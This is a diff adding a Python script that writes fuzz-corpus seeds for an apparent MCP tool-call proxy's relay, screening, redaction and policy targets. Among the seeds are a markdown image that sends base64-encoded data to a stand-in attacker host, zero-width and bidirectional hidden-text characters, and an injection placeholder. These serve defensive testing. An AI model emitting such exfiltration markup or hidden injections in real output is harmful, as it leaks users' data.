@@ -1,0 +1,77 @@
+#!/usr/bin/env python3
+"""Write the starting corpus for fuzz/fuzz_toolpin.py from conformance/fuzz-seeds.json.
+
+Each seed is stored once per target, prefixed with the target's selector byte, so the
+coverage-guided fuzzer starts from real MCP messages for every target.
+"""
+
+from __future__ import annotations
+
+import hashlib
+import json
+import sys
+from pathlib import Path
+
+ROOT = Path(__file__).resolve().parent.parent
+sys.path.insert(0, str(ROOT / "fuzz"))
+from fuzz_toolpin import TARGETS  # noqa: E402
+
+SEEDS = ROOT / "conformance" / "fuzz-seeds.json"
+
+
+def seed_payloads() -> dict[str, list[bytes]]:
+    data = json.loads(SEEDS.read_text(encoding="utf-8"))
+    values = {k: "".join(v) for k, v in data["values"].items()}
+
+    def sub(s: str) -> str:
+        for k, v in values.items():
+            s = s.replace(k, v)
+        return s
+
+    def dump(items: list) -> list[bytes]:
+        out = []
+        for it in items:
+            text = it if isinstance(it, str) else json.dumps(it)
+            out.append(sub(text).encode("utf-8"))
+        return out
+
+    client, server = dump(data["client"]), dump(data["server"])
+    junk = [json.dumps(j).encode() for j in data["junk"]]
+    text = [
+        values["$INJECTION"].encode(),
+        ("key " + values["$SECRET"] + " mail a.b@example.com").encode(),
+        b"hidden \xe2\x80\x8b\xe2\x80\x8b\xe2\x80\x8b text \xe2\x80\xae",
+        b"![x](https://evil.example/?d=c2VjcmV0LWRhdGEtaGVyZQ==)",
+    ]
+    policies = [
+        b'{"tools": {"run_shell": {"allow": false}}}',
+        b"default: deny\ntools:\n  read_file:\n    args:\n"
+        + b"      path:\n        path_prefixes: [/ok]\n",
+        b'{"tools": {"x": {"args": {"u": {"hosts": ["*.example.com"]}}}}}',
+    ]
+    every = client + server + junk
+    return {
+        "relay-parse": every,
+        "relay-client": client + junk,
+        "relay-server": server + junk,
+        "screen": text + server,
+        "redact": text + server,
+        "policy": policies + client,
+        "canonical": every,
+    }
+
+
+def main() -> None:
+    out = Path(sys.argv[1]) if len(sys.argv) > 1 else ROOT / "fuzz" / "corpus"
+    out.mkdir(parents=True, exist_ok=True)
+    n = 0
+    for idx, name in enumerate(TARGETS):
+        for payload in seed_payloads()[name]:
+            blob = bytes([idx]) + payload
+            (out / f"{name}-{hashlib.sha256(blob).hexdigest()[:16]}").write_bytes(blob)
+            n += 1
+    print(f"wrote {n} seeds to {out}")
+
+
+if __name__ == "__main__":
+    main()
